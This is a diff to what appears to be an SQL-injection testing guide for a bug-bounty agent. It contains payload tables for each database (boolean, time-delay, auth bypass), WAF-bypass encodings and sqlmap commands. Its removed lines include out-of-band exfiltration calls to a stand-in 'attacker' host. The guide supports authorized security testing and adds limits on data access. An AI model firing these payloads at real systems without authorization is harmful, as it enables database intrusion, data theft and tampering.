@@ -41,10 +41,28 @@ SQLi remains one of the most durable and impactful vulnerability classes. Modern
 **Out-of-Band (OAST)**
 - DNS/HTTP callbacks via DB-specific primitives
 
+## Quiet first probes — prove evaluation before any payload
+
+These look like normal input to a WAF and tell you the value reaches a SQL
+expression. Same response as the original value = evaluated.
+
+| Context | Original | Probe | Means |
+|---|---|---|---|
+| numeric | `id=7` | `id=8-1`, `id=7*1`, `id=(7)` | arithmetic evaluated server-side |
+| string, Postgres/Oracle/SQLite | `q=abc` | `q=ab'\|\|'c` | `\|\|` concatenation |
+| string, MySQL | `q=abc` | `q=ab' 'c` (adjacent literals) | MySQL literal concatenation |
+| string, MSSQL | `q=abc` | `q=ab'+'c` (send `+` as `%2b`) | `+` concatenation |
+| any | `x` | `x'` then `x''` | error / different page, then back to normal = quote breaks and escapes |
+| ORDER BY / sort | `sort=name` | `sort=name ASC` vs `sort=name DESC`, `sort=1`, `sort=(SELECT 1)` | identifier context, no quotes needed |
+
+The concatenation probe also names the DBMS before you send a single
+DBMS-specific function.
+
 ## Payload Tables — per detection channel
 
 Every payload states its channel and what confirms it. `CANARY` is a per-test
-unique token; comment styles differ per DBMS and are noted inline.
+unique token; comment styles differ per DBMS and are noted inline. `--` must be
+followed by a space in MySQL, so the portable form is `-- -`.
 
 ### Boolean differential — the reliable oracle
 
@@ -56,7 +74,10 @@ a bonus.
 | generic string | `' AND 1=1-- -` | `' AND 1=2-- -` |
 | numeric | ` AND 1=1` | ` AND 1=2` |
 | MySQL | `' AND 1=1#` | `' AND 1=2#` |
-| Oracle | `' AND 1=1--` | `' AND 1=2--` (no `-- -`) |
+| Oracle | `' AND 1=1--` | `' AND 1=2--` |
+| ORDER BY (MySQL) | `sort=IF(1=1,name,price)` | `sort=IF(1=2,name,price)` — row order flips |
+| ORDER BY (any) | `sort=(CASE WHEN 1=1 THEN name ELSE price END)` | `... 1=2 ...` |
+| LIKE / search | `q=a%' AND 1=1 AND '%'='` | `q=a%' AND 1=2 AND '%'='` |
 | MSSQL | `' AND 1=1--` | `' AND 1=2--` |
 | Postgres | `' AND 1=1--` | `' AND 1=2--` |
 
@@ -77,10 +98,12 @@ Always pair with a control request; measure the delta, not the latency.
 
 | DBMS | Payload | Delay |
 |---|---|---|
-| MySQL | `' AND SLEEP(5)-- -` | 5s |
+| MySQL | `' AND SLEEP(5)-- -` | 5s (per matching row: use `(SELECT 1 FROM (SELECT SLEEP(5))x)` to sleep once) |
 | MySQL (sleep blocked) | `' AND BENCHMARK(50000000,MD5('x'))-- -` | CPU-bound, ~2-5s |
-| Postgres | `'; SELECT pg_sleep(5)--` | 5s |
-| MSSQL | `'; WAITFOR DELAY '0:0:5'--` | 5s |
+| Postgres (no stacking) | `' AND 1=(SELECT 1 FROM pg_sleep(5))--`, `'\|\|pg_sleep(5)--` | 5s |
+| Postgres (stacked) | `'; SELECT pg_sleep(5)--` | 5s |
+| MSSQL (stacked) | `'; WAITFOR DELAY '0:0:5'--` | 5s |
+| MSSQL (no stacking) | `' AND 1=(SELECT COUNT(*) FROM sys.all_objects a, sys.all_objects b)--` | heavy join, seconds |
 | Oracle | `' AND dbms_pipe.receive_message(('a'),5)='a'--` | 5s |
 | SQLite | `' AND 1=randomblob(500000000)/1000000000--` | heavy, seconds |
 
@@ -115,6 +138,36 @@ Full method (confirm it is the WAF, bisect the blocked token, request-level tric
 | null byte (legacy) | `%00` before the payload |
 | encoding the quote | `'` → `%27` → `%2527` |
 | keyword splitting across params | `?q=UNION&q=SELECT` (HPP) |
+| JSON operators in SQL (many WAFs do not parse them) | `' OR JSON_EXTRACT('{"a":1}','$.a')=1-- -` (MySQL), `' OR '{"a":1}'::jsonb @> '{"a":1}'::jsonb--` (Postgres) |
+| move the payload to another encoding | same parameter as JSON body (`'` for the quote), XML entities (`&#x27;`), or multipart — WAF rules often only decode one; `charset=ibm037` bodies on ASP.NET/IIS |
+| no space after a number (MySQL) | `1e0UNION SELECT`, `-1.0UNION SELECT` |
+
+### Second-order — stored now, executed later
+
+The value is safely inserted, then concatenated into a query by another feature:
+username used in an admin report, a saved filter or search, a profile field
+used in a "similar users" query, an export job, a background sync. Store a
+quote-breaking marker (`baz'"<CANARY>`) in every field you can save, then walk
+every feature that reads it back (reports, exports, admin views, emails) and
+watch for SQL errors or 500s. Confirm with a stored boolean pair (two accounts
+or two saved objects, one `' AND '1'='1`, one `' AND '1'='2`) and show the
+feature behaves differently. sqlmap: `--second-url=<url that renders it>`.
+
+### Running sqlmap without wasting turns
+
+Full flags: `tooling/sqlmap`. Save the exact request (with cookies and CSRF
+token) from the proxy, mark the point with `*`, and narrow it:
+
+```bash
+sqlmap -r req.txt -p q --batch --dbms=postgresql --technique=BT --level 3 --risk 1 \
+  --random-agent --flush-session --threads 2
+# confirmed: minimal evidence only
+sqlmap -r req.txt -p q --batch --current-user --current-db --hostname
+```
+
+`--risk 3` adds `OR`-based payloads that can update or delete every row in an
+UPDATE/DELETE query: never on production. No `--dump`, `--os-shell` or
+`--file-write`: prove with metadata, per the proof standard below.
 
 ### Authentication bypass — login forms
 
@@ -126,24 +179,9 @@ Full method (confirm it is the WAF, bisect the blocked token, request-level tric
 | `') OR 1=1-- -` | parenthesised query |
 | `' OR 1=1 LIMIT 1#` | returns one row where many would error |
 
-### NoSQL / non-SQL siblings (quick reference)
-
-| Backend | Probe |
-|---|---|
-| MongoDB | `{"$ne": null}`, `{"$gt": ""}`, `{"$regex": ".*"}` |
-| MongoDB auth bypass | `{"user": {"$ne": ""}, "pass": {"$ne": ""}}` |
-| CouchDB | `?startkey="_design"&endkey="_design\uffff"` |
-| Redis (if reachable) | `KEYS *`, `EVAL "return 1" 0` |
-
-### Proof standard
-
-| Claim | Minimum evidence |
-|---|---|
-| SQLi exists | boolean differential with two requests, or a time delta > 3× baseline |
-| data read | table name + one record — not "data returned" |
-| file read | `LOAD_FILE`/`pg_read_file` output of `/etc/hostname` |
-| write | `INTO OUTFILE` landing, fetched back |
-| RCE | `xp_cmdshell`/`COPY TO PROGRAM` output with a fresh canary |
+JSON bodies and Mongo-style operators: `nosql_injection`.
+Run login bypass payloads against **your own** username (`<you>'-- -`); the
+bare `' OR 1=1` form logs you in as whoever the first row is.
 
 ## DBMS Primitives
 
@@ -181,35 +219,11 @@ Full method (confirm it is the WAF, bisect the blocked token, request-level tric
 - Error-based: `to_number`/`to_date` conversions, `XMLType`
 - File: `UTL_FILE` with directory objects (privileged)
 
-## Key Vulnerabilities
+## Extraction notes
 
-### UNION-Based Extraction
-
-- Determine column count and types via `ORDER BY n` and `UNION SELECT null,...`
-- Align types with `CAST`/`CONVERT`; coerce to text/json for rendering
-- When UNION is filtered, switch to error-based or blind channels
-
-### Blind Extraction
-
-- Branch on single-bit predicates using `SUBSTRING`/`ASCII`, `LEFT`/`RIGHT`, or JSON/array operators
-- Binary search on character space for fewer requests
-- Encode outputs (hex/base64) to normalize
-- Gate delays inside subqueries to reduce noise: `AND (SELECT CASE WHEN (predicate) THEN pg_sleep(0.5) ELSE 0 END)`
-
-### Out-of-Band
-
-- Prefer OAST to minimize noise and bypass strict response paths
-- Embed data in DNS labels or HTTP query params
-- MSSQL: `xp_dirtree \\\\<data>.attacker.tld\\a`
-- Oracle: `UTL_HTTP.REQUEST('http://<data>.attacker')`
-- MySQL: `LOAD_FILE` with UNC path
-
-### Write Primitives
-
-- Auth bypass: inject OR-based tautologies or subselects into login checks
-- Privilege changes: update role/plan/feature flags when UPDATE is injectable
-- File write: `INTO OUTFILE`/`DUMPFILE`, `COPY TO`, `xp_cmdshell` redirection
-- Job/proc abuse: schedule tasks or create procedures/functions when permissions allow
+- UNION: align types with `CAST`/`CONVERT` (text/json) when a column rejects strings; when UNION is filtered, switch to error-based or blind.
+- Blind: branch on one predicate (`ASCII(SUBSTRING(x,i,1))>m`), binary search (7 requests per character), gate delays inside a subquery so only the true branch sleeps: `AND (SELECT CASE WHEN (pred) THEN pg_sleep(1) ELSE 0 END)`.
+- Injection in UPDATE/INSERT (profile save, settings): the same channels work, but every request writes — test on your own row only, and never use `OR`-based payloads that widen the `WHERE` of an UPDATE/DELETE.
 
 ### ORM and Query Builders
 
@@ -225,42 +239,18 @@ Full method (confirm it is the WAF, bisect the blocked token, request-level tric
 - Full-text/search helpers: `MATCH AGAINST`, `to_tsvector`/`to_tsquery` with payload mixing
 - XML/JSON functions: error generation via malformed documents/paths
 
-## Bypass Techniques
+## Bypass Techniques (beyond the WAF ladder above)
 
-**Whitespace/Spacing**
-- `/**/`, `/**/!00000`, comments, newlines, tabs
-- `0xe3 0x80 0x80` (ideographic space)
-
-**Keyword Splitting**
-- `UN/**/ION`, `U%4eION`, backticks/quotes, case folding
-
-**Numeric Tricks**
-- Scientific notation, signed/unsigned, hex (`0x61646d696e`)
-
-**Encodings**
-- Double URL encoding, mixed Unicode normalizations (NFKC/NFD)
-- `char()`/`CONCAT_ws` to build tokens
-
-**Clause Relocation**
-- Subselects, derived tables, CTEs (`WITH`), lateral joins to hide payload shape
+- Build blocked strings without quotes: hex `0x61646d696e`, `CHAR(97,100)`, `CHR(97)||CHR(100)`
+- Hide payload shape in subselects, derived tables, CTEs (`WITH`), lateral joins
+- Unicode normalization (NFKC) when the app normalizes after the WAF: fullwidth `＇` → `'`
 
 ## Testing Methodology
 
-1. **Identify query shape** - SELECT/INSERT/UPDATE/DELETE, presence of WHERE/ORDER/GROUP/LIMIT/OFFSET
-2. **Determine input influence** - User input in identifiers vs values
-3. **Confirm injection class** - Reflective errors, boolean diffs, timing, or out-of-band callbacks
-4. **Choose quietest oracle** - Prefer error-based or boolean over noisy time-based
-5. **Establish extraction channel** - UNION (if visible), error-based, boolean bit extraction, time-based, or OAST/DNS
-6. **Pivot to metadata** - version, current user, database name
-7. **Target high-value tables** - auth bypass, role changes, filesystem access if feasible
-
-## Validation
-
-1. Show a reliable oracle (error/boolean/time/OAST) and prove control by toggling predicates
-2. Extract verifiable metadata (version, current user, database name) using the established channel
-3. Retrieve or modify a non-trivial target (table rows, role flag) within legal scope
-4. Provide reproducible requests that differ only in the injected fragment
-5. Where applicable, demonstrate defense-in-depth bypass (WAF on, still exploitable via variant)
+1. **Query shape** — SELECT/INSERT/UPDATE/DELETE; value vs identifier (ORDER BY, column names) context.
+2. **Quiet probe** — arithmetic or concatenation equivalence (table above).
+3. **Oracle** — boolean pair first, then error, then time, then OAST.
+4. **Metadata only** — version, current user, database name, one table count; then stop and report.
 
 ## False Positives
 
@@ -269,25 +259,12 @@ Full method (confirm it is the WAF, bisect the blocked token, request-level tric
 - Artificial delays from network/CPU unrelated to injected function calls
 - Parameterized queries with no string concatenation, verified by code review
 
-## Impact
-
-- Direct data exfiltration and privacy/regulatory exposure
-- Authentication and authorization bypass via manipulated predicates
-- Server-side file access or command execution (platform/privilege dependent)
-- Persistent supply-chain impact via modified data, jobs, or procedures
-
 ## Pro Tips
 
-1. Pick the quietest reliable oracle first; avoid noisy long sleeps
-2. Normalize responses (length/ETag/digest) to reduce variance when diffing
-3. Aim for metadata then jump directly to business-critical tables; minimize lateral noise
-4. When UNION fails, switch to error- or blind-based bit extraction; prefer OAST when available
-5. Treat ORMs as thin wrappers: raw fragments often slip through; audit `whereRaw`/`orderByRaw`
-6. Use CTEs/derived tables to smuggle expressions when filters block SELECT directly
-7. Exploit JSON/JSONB operators in Postgres and JSON functions in MySQL for side channels
-8. Keep payloads portable; maintain DBMS-specific dictionaries for functions and types
-9. Validate mitigations with negative tests and code review; parameterize operators/lists correctly
-10. Document exact query shapes; defenses must match how the query is constructed, not assumptions
+1. Normalize responses (length/ETag/digest) before diffing; dynamic pages hide a boolean oracle in noise.
+2. Treat ORMs as thin wrappers: raw fragments (`whereRaw`, `orderByRaw`, sort/filter params) are where SQLi survives in modern apps.
+3. Headers, cookies, tracking ids and export/report filters are injected far more often than search boxes, which everyone tests.
+4. Retest fixed reports and their siblings (same parameter on another endpoint, another API version).
 
 ## Real-world patterns
 
@@ -312,12 +289,9 @@ Patterns the highest-paid public reports in this class share (query `search_disc
 
 - Boolean or time differential pair (true/false or 0 s/5 s, three runs), then minimal data: `version()`, `current_user`, database name, a table **count** — per `exploitation/post_exploitation` database rules.
 - sqlmap output is supporting evidence, not proof: reproduce the key request by hand in `evidence_steps`.
+- The two requests must differ only in the injected fragment; if a WAF was in the way, show the blocked form and the variant that passed.
 
 ## Triage reality
 
 - Rejected: SQL errors without a demonstrated differential, injection only into your own data with no read primitive, "sqlmap says vulnerable" with no reproducible request.
 - High/critical: any data read across the database; stacked queries / file write / command execution are critical.
-
-## Summary
-
-Modern SQLi succeeds where authorization and query construction drift from assumptions. Bind parameters everywhere, avoid dynamic identifiers, and validate at the exact boundary where user input meets SQL.
